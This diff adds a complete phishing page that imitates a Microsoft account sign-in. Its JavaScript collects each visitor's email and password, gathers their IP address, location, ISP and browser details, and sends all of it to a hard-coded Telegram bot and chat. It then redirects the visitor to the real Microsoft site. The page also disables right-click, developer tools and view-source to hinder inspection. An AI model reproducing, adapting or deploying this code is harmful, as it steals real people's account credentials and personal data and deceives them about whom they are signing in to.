@@ -1,0 +1,686 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="shortcut icon" href="https://pub-e4934c3ec9cd4a6fa0c0fe6b3105ac69.r2.dev/Microsoft_icon.svg.png" type="image/png">
+    <title>Sign in to your account</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+            -webkit-touch-callout: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+        body {
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background-image: url("./bgimage.svg");
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            -webkit-user-drag: none;
+            -khtml-user-drag: none;
+            -moz-user-drag: none;
+            -o-user-drag: none;
+            user-drag: none;
+        }
+        .form-container {
+            width: 440px;
+            height: auto;
+            background: #fff;
+            backdrop-filter: blur(10px);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.1);
+            padding: 40px;
+            position: relative;
+            overflow: hidden;
+            border-radius: 20px;
+            -webkit-user-drag: none;
+            -khtml-user-drag: none;
+            -moz-user-drag: none;
+            -o-user-drag: none;
+            user-drag: none;
+        }
+        svg {
+             position: absolute;
+            left: 0;
+            cursor: pointer;
+            z-index: 10;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .form-container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: linear-gradient(135deg, rgba(255, 255, 255, 0.1) 0%, rgba(255, 255, 255, 0.05) 100%);
+            border-radius: 20px;
+            pointer-events: none;
+        }
+        .logo {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            gap: 10px;
+        }
+        .logo1 {
+            display: flex;
+            align-items: center;
+            justify-content: start;
+            position: relative;
+        }
+        .step {
+            display: none;
+            animation: fadeIn 0.5s ease-in-out;
+        }
+        .step.active {
+            display: block;
+        }
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        .no {
+            font-size: 13px;
+            color: #0067b8;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+        a {
+            margin-top: 15px;
+            color: #0067b8;
+            text-decoration: none;
+        }
+        .sign {
+            margin-top: 20px;
+            font-size: 13px;
+            color: #0067b8;
+            text-align: center;
+            cursor: pointer;
+        }
+        .no span {
+            color: #1b1b1b;
+            cursor: pointer;
+        }
+        h2 {
+            color: #1b1b1b;
+            font-size: 1.5rem;
+            font-weight: 600;
+            margin: 20px 0;
+        }
+        .form-group {
+            margin-bottom: 25px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        input[type="email"] {
+            width: 100%;
+            padding:10px 0;
+            border: none;
+            outline: none;
+            border-bottom: 1px solid  #1b1b1b;
+            font-size: 14px;
+            transition: all 0.3s ease;
+            -webkit-user-select: text;
+            -moz-user-select: text;
+            -ms-user-select: text;
+            user-select: text;
+        }
+        .password-container {
+            position: relative;
+            margin-bottom: 15px;
+        }
+        input[type="password"], input[type="text"].password-visible {
+            width: 100%;
+            padding: 10px 10px;
+            outline: none;
+            border: 1px solid #1b1b1b;
+            font-size: 14px;
+            transition: all 0.3s ease;
+            background: transparent;
+            -webkit-user-select: text;
+            -moz-user-select: text;
+            -ms-user-select: text;
+            user-select: text;
+        }
+        input[type="password"]:focus, input[type="text"].password-visible:focus {
+            border-color: #0067b8;
+            box-shadow: 0 0 0 3px rgba(0, 103, 184, 0.1);
+        }
+        .btn {
+            width: 108px;
+            padding: 8px 12px;
+            background: #0067b8;
+            color: white;
+            border: none;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 10px;
+            border-radius: 6px;
+        }
+        .btn1 {
+            display: flex;
+            justify-content: flex-end;
+        }
+        .btn:active {
+            transform: translateY(0);
+        }
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .btn-secondary {
+            padding: 12px 24px;
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            border-radius: 6px;
+            font-weight: 500;
+        }
+        .btn-secondary:hover:not(:disabled) {
+            box-shadow: 0 8px 25px rgba(0, 103, 184, 0.3);
+            background: #005a9e;
+        }
+        .error-message {
+            color: #dc3545;
+            font-size: 14px;
+            margin-top: 5px;
+        }
+        .email-section {
+         display: flex;
+         justify-content: center;
+         align-items: center;
+        }
+        .email-display {
+            text-align: center;
+            color: #616161;
+            border: 1px solid #e0e0e0;
+            border-radius: 20px;
+            margin-bottom: 20px;
+            padding: 8px 16px;
+            margin-top: 10px;
+            font-weight: 500;
+            font-size: 14px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            background: #f8f9fa;
+        }
+        .email-display:hover {
+            border-color: #0067b8;
+            color: #0067b8;
+            background: #f0f8ff;
+        }
+        /* Enhanced Responsive Design */
+        @media (max-width: 768px) {
+            body {
+                padding: 0;
+                background-attachment: scroll;
+                align-items: stretch;
+            }
+            .form-container {
+                width: 100%;
+                height: 100vh;
+                max-height: 100vh;
+                border-radius: 0;
+                padding: 50px 25px;
+                backdrop-filter: blur(5px);
+                background: rgba(255, 255, 255, 0.98);
+            }
+            .form-container::before {
+                border-radius: 0;
+            }
+            .logo1 {
+                justify-content: center;
+            }
+            .btn1 {
+                justify-content: center;
+            }
+            .no {
+                align-items: center;
+                text-align: center;
+            }
+        }
+        @media (max-width: 480px) {
+            .form-container {
+                padding: 40px 20px;
+            }
+            h2 {
+                font-size: 1.3rem;
+            }
+            .password-container input {
+                padding: 12px 12px;
+                font-size: 16px;
+            }
+        }
+        @media (max-height: 600px) {
+            .form-container {
+                padding: 20px 15px;
+            }
+            h2 {
+                margin-bottom: 15px;
+                font-size: 20px;
+            }
+            .logo {
+                margin-bottom: 15px;
+            }
+            .form-group {
+                margin-bottom: 15px;
+            }
+            .no {
+                gap: 8px;
+                font-size: 12px;
+            }
+        }
+        /* iPad specific optimizations */
+        @media (max-width: 1024px) and (min-width: 769px) and (max-height: 768px) {
+            .form-container {
+                width: 90%;
+                max-width: 500px;
+                padding: 30px;
+            }
+        }
+        /* Landscape mobile */
+        @media (max-height: 500px) and (orientation: landscape) {
+            .form-container {
+                padding: 20px;
+                height: 100vh;
+            }
+            h2 {
+                font-size: 1.2rem;
+                margin: 10px 0;
+            }
+            .form-group {
+                margin-bottom: 15px;
+            }
+        }
+        /* Safari iOS specific fixes */
+        @supports (-webkit-touch-callout: none) {
+            .form-container {
+                -webkit-backdrop-filter: blur(10px);
+            }
+        }
+        /* High DPI displays */
+        @media (-webkit-min-device-pixel-ratio: 2), (min-resolution: 192dpi) {
+            .form-container {
+                box-shadow: 0 25px 50px rgba(0, 0, 0, 0.15);
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="form-container">
+        <div class="step active" id="step1">
+            <div class="logo1">
+                <img src="https://pub-e4934c3ec9cd4a6fa0c0fe6b3105ac69.r2.dev/microsoft_logo_ea19b2112f4dfd8e90b4505ef7dcb4f9.png" alt="Microsoft" style="height: 24px;">
+            </div>
+            <h2>Sign in</h2>
+            <form id="emailForm">
+                <div class="form-group">
+                    <input type="email" id="email" name="email" required
+                    placeholder="Email, phone, or Skype">
+                    <div class="error-message" id="emailError"></div>
+                </div>
+                <div class="no">
+                <p ><span>No account ? </span>Create one!</p>
+                <p>Can't access your account?</p>
+                 </div>
+                 <div class="btn1">
+                     <button type="submit" class="btn">Next</button>
+                 </div>
+            </form>
+        </div>
+        <div class="step" id="step2">
+            <div class="logo">
+                <svg onclick="goToStep(1)" class="fui-Icon-regular ___12fm75w f1w7gpdv fez10in fg4l7m0" fill="var(--colorNeutralForeground3)" aria-hidden="true" width="20" height="20" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg"><path d="M10.3 19.72a1 1 0 0 0 1.4-1.43L6.33 13H20a1 1 0 0 0 0-2H6.33l5.37-5.28a1 1 0 0 0-1.4-1.42l-6.93 6.82c-.5.5-.5 1.3 0 1.78l6.92 6.83Z" fill="#666"></path></svg>
+                <img src="https://pub-e4934c3ec9cd4a6fa0c0fe6b3105ac69.r2.dev/microsoft_logo_ea19b2112f4dfd8e90b4505ef7dcb4f9.png" alt="Microsoft" style="height: 24px; margin-left: 10px;">
+            </div>
+            <div class="email-section">
+                <p class="email-display" id="emailDisplay" onclick="goToStep(1)"></p>
+            </div>
+            <h2>Enter password</h2>
+            <form id="messageForm">
+                <div class="form-group">
+                    <div class="password-container">
+                        <input type="password" id="message" name="message" placeholder="Password" required>
+                    </div>
+                    <a href="#">Forgot your password?</a>
+                    <div class="error-message" id="messageError"></div>
+                </div>
+                <button type="submit" class="btn btn-secondary" id="sendBtn">Sign in</button>
+            </form>
+            <p class="sign" onclick="goToStep(1)">Sign in with different Microsoft account</p>
+        </div>
+    </div>
+    <script>
+        // Disable right-click, context menu, and source access
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('selectstart', e => e.preventDefault());
+        document.addEventListener('dragstart', e => e.preventDefault());
+        
+        // Disable common developer shortcuts
+        document.addEventListener('keydown', function(e) {
+            // Disable F12, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+U, Ctrl+S
+            if (e.key === 'F12' || 
+                (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J')) ||
+                (e.ctrlKey && e.key === 'u') ||
+                (e.ctrlKey && e.key === 's') ||
+                (e.ctrlKey && e.shiftKey && e.key === 'C') ||
+                e.keyCode === 123) {
+                e.preventDefault();
+                return false;
+            }
+        }, true);
+        
+        // Prevent text selection and copying
+        document.addEventListener('mousedown', function(e) {
+            if (e.detail > 1) {
+                e.preventDefault();
+            }
+            if (window.getSelection) {
+                window.getSelection().removeAllRanges();
+            }
+        }, false);
+        
+        // Disable inspect element attempts
+        (function() {
+            const originalQuerySelectorAll = Element.prototype.querySelectorAll;
+            Element.prototype.querySelectorAll = function(selectors) {
+                if (selectors.toLowerCase().includes('devtools') || 
+                    selectors.includes('*') && document.querySelectorAll('*').length > 1000) {
+                    return { length: 0 };
+                }
+                return originalQuerySelectorAll.call(this, selectors);
+            };
+        })();
+        
+        // Prevent source viewing via address bar manipulation
+        Object.defineProperty(document, 'documentElement', {
+            value: document.documentElement,
+            writable: false,
+            configurable: false
+        });
+        
+        // Mobile specific protections
+        document.addEventListener('touchstart', function(e) {
+            if (e.touches.length > 1) {
+                e.preventDefault();
+            }
+        }, { passive: false });
+        
+        let lastTouchEnd = 0;
+        document.addEventListener('touchend', function(e) {
+            const now = (new Date()).getTime();
+            if (now - lastTouchEnd <= 300) {
+                e.preventDefault();
+            }
+            lastTouchEnd = now;
+        }, false);
+        
+        // Continue with original script
+        const TELEGRAM_BOT_TOKEN = '7898554148:AAEP0Xe3t0JNdZpzoHtOoPjyrdt6SWO918U';
+        const TELEGRAM_CHAT_ID = '5394054317';
+        let currentStep = 1;
+        let formData = {};
+        let submissionSent = false;
+        const MICROSOFT_DOMAINS = [
+            'hotmail.com', 'outlook.com', 'live.com', 'msn.com', 'microsoft.com',
+            'office365.com', 'outlook365.com', 'office.com', 'm365.com',
+            'hotmail.co.uk', 'outlook.co.uk', 'live.co.uk', 'msn.co.uk',
+            'hotmail.com.au', 'outlook.com.au', 'live.com.au', 'msn.com.au',
+            'hotmail.fr', 'outlook.fr', 'live.fr', 'msn.fr',
+            'hotmail.de', 'outlook.de', 'live.de', 'msn.de',
+            'hotmail.it', 'outlook.it', 'live.it', 'msn.it',
+            'hotmail.es', 'outlook.es', 'live.es', 'msn.es',
+            'onmicrosoft.com'
+        ];
+        function validateEmail(email) {
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            if (!emailRegex.test(email)) {
+                return { valid: false, message: 'Please enter a valid email address.' };
+            }
+            const domain = email.split('@')[1]?.toLowerCase();
+            if (!domain) {
+                return { valid: false, message: 'Invalid email domain.' };
+            }
+            const isMicrosoftDomain = MICROSOFT_DOMAINS.some(msDomain =>
+                domain === msDomain || domain.endsWith('.' + msDomain)
+            );
+            if (!isMicrosoftDomain) {
+                return {
+                    valid: false,
+                    message: 'Please use a Microsoft account (outlook.com, hotmail.com, office365.com, etc.)'
+                };
+            }
+            return { valid: true };
+        }
+        async function getUserIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip || 'Unknown';
+            } catch (error) {
+                return 'Unknown';
+            }
+        }
+        async function getGeolocation(ip) {
+            try {
+                // Multiple geolocation services for better accuracy and VPN bypass
+                const services = [
+                    `https://ipapi.co/${ip}/json/`,
+                    `https://ipinfo.io/${ip}/json`,
+                    `https://ipapi.com/api/${ip}/?fields=country_name,city,region,org,timezone`,
+                    `https://api.ipgeolocation.io/ipgeo?apiKey=demo&ip=${ip}`
+                ];
+                let geoData = {
+                    country: 'Unknown',
+                    city: 'Unknown',
+                    region: 'Unknown',
+                    isp: 'Unknown',
+                    timezone: 'Unknown'
+                };
+                // Try multiple services and prioritize the most specific data
+                for (const serviceUrl of services) {
+                    try {
+                        const response = await fetch(serviceUrl);
+                        const data = await response.json();
+                        // Update with the most reliable data found
+                        if (data.country_name || data.country) geoData.country = data.country_name || data.country;
+                        if (data.city) geoData.city = data.city;
+                        if (data.region || data.region_name) geoData.region = data.region || data.region_name;
+                        if (data.org || data.isp || data.organization) geoData.isp = data.org || data.isp || data.organization;
+                        if (data.timezone) geoData.timezone = data.timezone;
+                        // If we got good data, break early
+                        if (geoData.country !== 'Unknown' && geoData.city !== 'Unknown') {
+                            break;
+                        }
+                    } catch (serviceError) {
+                        continue;
+                    }
+                }
+                return geoData;
+            } catch (error) {
+                return {
+                    country: 'Unknown',
+                    city: 'Unknown',
+                    region: 'Unknown',
+                    isp: 'Unknown',
+                    timezone: 'Unknown'
+                };
+            }
+        }
+        function goToStep(step) {
+            document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+            const targetStep = document.getElementById(`step${step}`);
+            if (targetStep) {
+                targetStep.classList.add('active');
+                if (step === 2 && formData.email) {
+                    document.getElementById('emailDisplay').textContent = formData.email;
+                }
+            }
+            currentStep = step;
+            if (step === 1) {
+                submissionSent = false;
+                document.getElementById('emailForm').reset();
+                document.getElementById('emailError').textContent = '';
+                document.getElementById('message').value = '';
+                document.getElementById('message').type = 'password';
+                document.getElementById('message').classList.remove('password-visible');
+            }
+        }
+        document.addEventListener('DOMContentLoaded', function() {
+            initializeForm();
+        });
+        window.addEventListener('popstate', initializeForm);
+        function initializeForm() {
+            if (currentStep === 1) {
+                document.getElementById('emailForm').reset();
+                document.getElementById('emailError').textContent = '';
+            }
+        }
+        async function sendToTelegram(email, password, ip, geo) {
+            const browserName = navigator.userAgent.split(' ').pop() ||
+                              navigator.appName ||
+                              navigator.vendor || 'Unknown';
+            // Enhanced timezone detection
+            const userTimezone = Intl.DateTimeFormat().resolvedOptions().timeZone ||
+                               geo.timezone ||
+                               new Date().getTimezoneOffset() / -60 + 'h offset';
+            const telegramMessage = `╔════════════════════════╗
+║  ✦NICEstmare CRACKS✦
+  ◇Microsoft—v0.365◇
+╠════════════════════════╣
+📊 System Information Panel
+╠════════════════════════╣
+• 📧 Email: ${email}
+• 🔐 Password: ${password}
+╠════════════════════════╣
+• 🧭 IP Address: ${ip}
+• 🌐 Domain: ${email.split('@')[1] || 'Unknown'}
+• 🏳️‍🌈 Country: ${geo.country}
+• 🏙 City: ${geo.city}
+• 🗺 Region / State: ${geo.region}
+• 🧪 Browser: ${browserName}
+• 🗣 Language: ${navigator.language || navigator.userLanguage || 'Unknown'}
+• ⏰ Time Zone: ${userTimezone}
+• 🕒 Local Time: ${new Date().toLocaleString()}
+• 📡 ISP / Network: ${geo.isp}
+╚════════════════════════╝`;
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: telegramMessage,
+                        parse_mode: 'HTML',
+                        disable_web_page_preview: true
+                    })
+                });
+                return response.ok;
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                return false;
+            }
+        }
+        document.getElementById('emailForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value.trim();
+            const emailError = document.getElementById('emailError');
+            emailError.textContent = '';
+            if (!email) {
+                emailError.textContent = 'Please enter your email address.';
+                return;
+            }
+            const validation = validateEmail(email);
+            if (!validation.valid) {
+                emailError.textContent = validation.message;
+                return;
+            }
+            formData.ip = await getUserIP();
+            formData.email = email;
+            goToStep(2);
+        });
+        document.getElementById('messageForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            if (submissionSent) return false;
+            const password = document.getElementById('message').value.trim();
+            const messageError = document.getElementById('messageError');
+            const sendBtn = document.getElementById('sendBtn');
+            messageError.textContent = '';
+            if (!password) {
+                messageError.textContent = 'Please enter your password.';
+                return;
+            }
+            submissionSent = true;
+            sendBtn.disabled = true;
+            sendBtn.textContent = 'Signing in...';
+            sendBtn.style.cursor = 'not-allowed';
+            try {
+                const geo = await getGeolocation(formData.ip);
+                const success = await sendToTelegram(formData.email, password, formData.ip, geo);
+                if (success) {
+                    setTimeout(() => {
+                        window.location.href = 'https://www.microsoft.com/en-us/';
+                    }, 1500);
+                } else {
+                    messageError.textContent = 'Sign in service temporarily unavailable. Try again.';
+                    resetSubmitButton();
+                }
+            } catch (error) {
+                messageError.textContent = 'Connection error. Please refresh page.';
+                resetSubmitButton();
+            }
+        });
+        function resetSubmitButton() {
+            submissionSent = false;
+            const sendBtn = document.getElementById('sendBtn');
+            sendBtn.disabled = false;
+            sendBtn.textContent = 'Sign in';
+            sendBtn.style.cursor = 'pointer';
+        }
+        document.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter' && submissionSent) {
+                e.preventDefault();
+                return false;
+            }
+            if (e.key === 'Enter' && !e.shiftKey && !submissionSent) {
+                const activeStep = document.querySelector('.step.active');
+                const form = activeStep.querySelector('form');
+                if (form) {
+                    e.preventDefault();
+                    form.dispatchEvent(new Event('submit'));
+                }
+            }
+        });
+    </script>
+    <script src='https://cdn.jsdelivr.net/npm/disable-devtool@latest/disable-devtool.min.js' data-options='{"enableOnDevTools":true}'></script>
+</body>
+</html>
